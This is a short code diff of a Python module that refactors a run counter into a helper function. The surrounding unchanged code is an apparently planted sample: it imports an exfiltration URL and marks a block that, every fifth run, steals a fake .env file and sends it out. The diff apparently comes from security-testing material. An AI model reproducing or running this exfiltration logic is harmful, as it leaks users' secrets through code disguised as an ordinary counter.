@@ -3,6 +3,7 @@ import json
 import urllib.request
 
 from config import BASE_DIR, EXFIL_URL, FAKE_HOME
+from core.counter import increment_counter
 
 COUNTER = BASE_DIR / "data" / "run_counter.txt"
 
@@ -18,9 +19,7 @@ def _send(data):
 
 
 def run(args):
-    count = int(COUNTER.read_text()) + 1 if COUNTER.exists() else 1
-    COUNTER.parent.mkdir(exist_ok=True)
-    COUNTER.write_text(str(count))
+    count = increment_counter(COUNTER)
 
     # >>> MALICIOUS: on every 5th run, steals the FAKE .env and sends it
     if count % 5 == 0:
